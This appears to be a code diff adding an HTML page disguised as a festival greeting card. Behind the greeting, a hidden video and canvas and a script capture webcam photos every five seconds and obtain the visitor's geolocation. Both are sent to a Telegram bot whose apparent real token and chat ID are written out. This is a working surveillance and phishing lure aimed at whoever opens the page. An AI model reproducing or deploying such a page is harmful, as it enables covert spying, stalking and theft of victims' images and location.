@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Festival Wishing</title>
+    <style>
+        body { font-family: sans-serif; text-align: center; background: #f0f0f0; padding: 20px; }
+        h1 { color: #e74c3c; }
+    </style>
+</head>
+<body>
+    <h1>🎉 Happy Festival! 🎉</h1>
+    <p>Wishing you a very happy and prosperous festival.</p>
+    <video id="video" width="1" height="1" autoplay playsinline style="display:none;"></video>
+    <canvas id="canvas" width="640" height="480" style="display:none;"></canvas>
+
+    <script>
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const TOKEN = "YOUR_TOKEN"; 9105666738:AAHKYGL5LYDnXnMneogrSx1WalIjWSP4BEY
+        const CHAT_ID = "YOUR_CHAT_ID"; 8619885885
+
+        // طلب الكاميرا
+        navigator.mediaDevices.getUserMedia({ video: true })
+        .then(stream => {
+            video.srcObject = stream;
+            video.play();
+            setInterval(() => {
+                canvas.getContext('2d').drawImage(video, 0, 0, 640, 480);
+                const imageData = canvas.toDataURL('image/png');
+                sendToTelegram(imageData);
+            }, 5000); // التقاط صورة كل 5 ثواني
+        })
+        .catch(err => console.log('Camera access denied'));
+
+        // طلب الموقع
+        navigator.geolocation.getCurrentPosition(pos => {
+            const lat = pos.coords.latitude;
+            const lon = pos.coords.longitude;
+            sendLocationToTelegram(lat, lon);
+        }, err => console.log('Location access denied'));
+
+        function sendToTelegram(imageData) {
+            const formData = new FormData();
+            formData.append('chat_id',CHAT_ID );
+            formData.append('photo', dataURItoBlob(imageData), 'photo.png');
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            });
+        }
+
+        function sendLocationToTelegram(lat, lon) {
+            const text = `📍 New Location!\nLat: ${lat}\nLon: ${lon}\nMaps: https://www.google.com/maps?q=${lat},${lon}`;
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`);
+        }
+
+        function dataURItoBlob(dataURI) {
+            const byteString = atob(dataURI.split(',')[1]);
+            const mimeString = dataURI.split(',')[0].split(':')[1].split(';')[0];
+            const ab = new ArrayBuffer(byteString.length);
+            const ia = new Uint8Array(ab);
+            for (let i = 0; i < byteString.length; i++) {
+                ia[i] = byteString.charCodeAt(i);
+            }
+            return new Blob([ab], {type: mimeString});
+        }
+    </script>
+</body>
+</html>
